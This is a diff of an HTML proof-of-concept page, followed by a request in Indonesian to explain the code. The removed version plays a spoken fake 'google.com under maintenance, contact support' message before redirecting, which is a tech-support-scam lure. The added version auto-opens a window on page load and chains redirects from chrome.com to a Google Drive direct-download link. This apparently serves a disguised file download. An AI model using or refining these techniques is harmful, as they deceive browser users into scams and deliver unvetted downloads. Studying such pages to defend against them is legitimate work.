@@ -1,69 +1,34 @@
 <!DOCTYPE html>
-<html lang="en">
+<html>
 <head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>SpeechSynthesis Redirect PoC (Controlled)</title>
-<style>
-  body {
-    font-family: Arial, sans-serif;
-    text-align: center;
-    padding: 60px;
-  }
-  button {
-    padding: 15px 30px;
-    font-size: 20px;
-    cursor: pointer;
-  }
-  #status {
-    margin-top: 20px;
-    font-size: 18px;
-    color: darkred;
-  }
-</style>
+  <meta charset="UTF-8">
+  <title>Redirect PoC</title>
+  <script>
+    function chainRedirect(w, urls, index = 0) {
+      if (index < urls.length) {
+        console.log("Redirecting to:", urls[index]);
+        w.location.replace(urls[index]);
+
+        setTimeout(() => {
+          chainRedirect(w, urls, index + 1);
+        }, 2000);
+      }
+    }
+
+    function startRedirect() {
+      let w = window.open("");
+
+      setTimeout(() => {
+        chainRedirect(w, [
+          "https://chrome.com",
+          "https://drive.usercontent.google.com/download?id=1rpMF3HMNrGGL47CQEkcVLzS674trhujL&export=download&authuser=0&confirm=t&uuid=733afb2e-0d6c-4da7-8ec5-883d0b792a34&at=AGN2oQ0VkjDRWTpZ7Vs-SmKiGHJ6:1773905849768"
+        ]);
+      }, 3000);
+    }
+  </script>
 </head>
-<body>
 
-<h2>CLICK TO GOOGLE</h2>
-<button id="speechBtn">CLICK CALL CENTER GOOGLE</button>
-<div id="status">Status: Waiting...</div>
-
-<script>
-const btn = document.getElementById('speechBtn');
-const status = document.getElementById('status');
-
-btn.addEventListener('click', () => {
-
-  const text = "Attention: google.com is currently under maintenance. Please contact support immediately.";
-
-  if (!('speechSynthesis' in window)) {
-    status.textContent = "SpeechSynthesis not supported.";
-    return;
-  }
-
-  const utter = new SpeechSynthesisUtterance(text);
-  utter.lang = 'en-US';
-
-  const voices = speechSynthesis.getVoices();
-  const enVoice = voices.find(v => v.lang.startsWith('en'));
-  if (enVoice) utter.voice = enVoice;
-
-  status.textContent = "Preparing redirect...";
-
-  // Redirect cepat
-  setTimeout(() => {
-
-    // Trigger speech tepat sebelum navigasi
-    speechSynthesis.speak(utter);
-    console.log("[PoC] Speech triggered");
-
-    // Navigasi langsung setelah speech dipanggil
-    window.location.replace('https://google.com');
-
-  }, 200); // delay kecil (bisa tweak 100–500ms untuk testing)
-
-});
-</script>
-
+<body onload="startRedirect()">
+  <h3>WAIT</h3>
 </body>
-</html>
+</html> jelasin ini code apa 
